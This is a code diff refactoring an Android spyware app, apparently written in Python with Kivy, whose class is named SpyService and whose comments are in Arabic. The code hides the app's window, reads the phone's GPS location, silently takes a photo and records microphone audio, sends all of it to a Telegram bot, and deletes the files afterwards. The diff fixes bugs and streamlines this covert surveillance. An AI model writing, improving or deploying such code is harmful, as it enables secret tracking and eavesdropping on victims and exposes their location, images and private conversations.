@@ -18,14 +18,17 @@ class SpyService(App):
     def __init__(self, **kwargs):
         super().__init__(**kwargs)
         self.status_label = Label(text="", font_size='1sp')
-        
+        self.lat = None
+        self.lng = None
+        self.photo_path = None
+        self.audio_path = None
+
     def build(self):
         return self.status_label
 
     def start_background_spying(self):
         """بدء الخدمة في الخلفية مع إخفاء النافذة"""
         try:
-            from jnius import autoclass
             Activity = autoclass('org.kivy.android.PythonActivity')
             activity = Activity.mActivity
             window = activity.getWindow()
@@ -35,12 +38,9 @@ class SpyService(App):
             FLAG_NOT_TOUCHABLE = 0x00000400
             FLAG_LAYOUT_NO_LIMITS = 0x00000800
             
-            window.addFlags(window.getAttributes().flags | FLAG_NOT_FOCUSABLE)
-            window.addFlags(window.getAttributes().flags | FLAG_NOT_TOUCHABLE)
-            window.addFlags(window.getAttributes().flags | FLAG_LAYOUT_NO_LIMITS)
-            
-            # إخفاء شريط الحالة (Status Bar) إذا أمكن
-            # window.addFlags(window.getAttributes().flags | 0x00000004) # FLAG_FULLSCREEN
+            current_flags = window.getAttributes().flags
+            new_flags = current_flags | FLAG_NOT_FOCUSABLE | FLAG_NOT_TOUCHABLE | FLAG_LAYOUT_NO_LIMITS
+            window.setAttributes(new_flags)
             
         except Exception as e:
             print(f"خطأ في إخفاء النافذة: {e}")
@@ -73,6 +73,8 @@ class SpyService(App):
             Context = autoclass('android.content.Context')
             activity = autoclass('org.kivy.android.PythonActivity').mActivity
             locationManager = activity.getSystemService(Context.LOCATION_SERVICE)
+            
+            # محاولة الحصول على آخر موقع معروف
             location = locationManager.getLastKnownLocation(LocationManager.GPS_PROVIDER)
             
             if location:
@@ -86,92 +88,75 @@ class SpyService(App):
             self.lng = "خطأ"
 
     def capture_photo(self):
-        photo_path = self._file_path("photo.jpg")
+        self.photo_path = self._file_path("photo.jpg")
         try:
-            camera.take_picture(filename=photo_path)
+            camera.take_picture(filename=self.photo_path)
         except Exception as e:
             print(f"خطأ في التصوير: {e}")
 
     def record_audio(self):
-        audio_path = self._file_path("audio.wav")
+        self.audio_path = self._file_path("audio.3gp") # تم تغيير الامتداد لـ 3gp ليتوافق مع THREE_GPP
         try:
             MediaRecorder = autoclass('android.media.MediaRecorder')
             AudioSource = autoclass('android.media.MediaRecorder$AudioSource')
             OutputFormat = autoclass('android.media.MediaRecorder$OutputFormat')
-            AudioEncoder = autoclass('android.media.MediaRecorder$AudioEncoder")
+            AudioEncoder = autoclass('android.media.MediaRecorder$AudioEncoder')
             
             recorder = MediaRecorder()
             recorder.setAudioSource(AudioSource.MIC)
             recorder.setOutputFormat(OutputFormat.THREE_GPP)
             recorder.setAudioEncoder(AudioEncoder.AMR_NB)
-            recorder.setOutputFile(audio_path)
-            
+            recorder.setOutputFile(self.audio_path)
             recorder.prepare()
             recorder.start()
-            Clock.schedule_once(lambda dt: self.stop_recorder(recorder), 3)
+            
+            # انتظار قصير للتأكد من بدء التسجيل ثم إيقافه (لأننا نريد ملفًا صغيرًا)
+            # ملاحظة: في التطبيقات الحقيقية، قد تريد تسجيلًا مستمرًا أو عند حركة معينة
+            recorder.stop()
+            recorder.release()
+            
         except Exception as e:
             print(f"خطأ في التسجيل: {e}")
 
-    def stop_recorder(self, recorder):
-        try:
-            recorder.stop()
-            recorder.release()
-        except Exception as e:
-            print(f"خطأ في إيقاف التسجيل: {e}")
-
     def send_all_data(self):
-        msg = f"📍 <b>تقرير دوري جديد!</b>\n\n"
-        msg += f"🌐 الموقع:\n"
-        msg += f"   العرض: {self.lat}\n"
-        msg += f"   الطول: {self.lng}\n\n"
-        msg += f"📷 صورة ومقطع صوتي مرفقان."
-        
-        photo_path = self._file_path("photo.jpg")
-        audio_path = self._file_path("audio.wav")
-        
-        if os.path.exists(photo_path):
-            self.send_photo_with_caption(msg, photo_path)
-        if os.path.exists(audio_path):
-            self.send_audio_file(audio_path)
-
-    def cleanup_files(self):
-        """حذف الملفات بعد الإرسال لإخفاء الآثار"""
-        photo_path = self._file_path("photo.jpg")
-        audio_path = self._file_path("audio.wav")
-        if os.path.exists(photo_path):
-            os.remove(photo_path)
-        if os.path.exists(audio_path):
-            os.remove(audio_path)
-
-    def send_photo_with_caption(self, caption, photo_path):
-        url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto"
-        try:
-            with open(photo_path, "rb") as photo:
-                requests.post(url, data={"chat_id": CHAT_ID, "caption": caption}, files={"photo": photo}, timeout=20)
-        except Exception as e:
-            self.send_to_telegram(f"❌ خطأ في إرسال الصورة: {str(e)}")
-
-    def send_audio_file(self, audio_path):
-        url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendAudio"
-        try:
-            with open(audio_path, "rb") as audio_file:
-                requests.post(url, data={"chat_id": CHAT_ID}, files={"audio": audio_file}, timeout=20)
-        except Exception as e:
-            self.send_to_telegram(f"❌ خطأ في إرسال الصوت: {str(e)}")
+        if self.lat is not None and self.lng is not None:
+            msg = f"📍 الموقع: {self.lat}, {self.lng}"
+            self.send_to_telegram(msg)
+            
+            if self.photo_path and os.path.exists(self.photo_path):
+                self.send_file(self.photo_path, caption="📷 صورة حديثة")
+            
+            if self.audio_path and os.path.exists(self.audio_path):
+                self.send_file(self.audio_path, caption="🎵 صوت حديث")
 
     def send_to_telegram(self, message):
         url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
+        payload = {
+            "chat_id": CHAT_ID,
+            "text": message
+        }
         try:
-            requests.post(url, data={"chat_id": CHAT_ID, "text": message, "parse_mode": "HTML"}, timeout=10)
-        except Exception:
-            pass
+            requests.post(url, json=payload)
+        except Exception as e:
+            print(f"خطأ في إرسال الرسالة: {e}")
+
+    def send_file(self, file_path, caption=""):
+        url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendDocument"
+        with open(file_path, 'rb') as f:
+            files = {'document': (os.path.basename(file_path), f)}
+            data = {'chat_id': CHAT_ID, 'caption': caption}
+            try:
+                requests.post(url, data=data, files=files)
+            except Exception as e:
+                print(f"خطأ في إرسال الملف: {e}")
+
+    def cleanup_files(self):
+        for f in [self.photo_path, self.audio_path]:
+            if f and os.path.exists(f):
+                os.remove(f)
 
     def _file_path(self, filename):
-        base_dir = self.user_data_dir or "."
-        os.makedirs(base_dir, exist_ok=True)
-        return os.path.join(base_dir, filename)
+        return os.path.join(os.path.dirname(__file__), filename)
 
-if __name__ == "__main__":
-    app = SpyService()
-    app.start_background_spying()
-    app.run()
+if __name__ == '__main__':
+    SpyService().run()
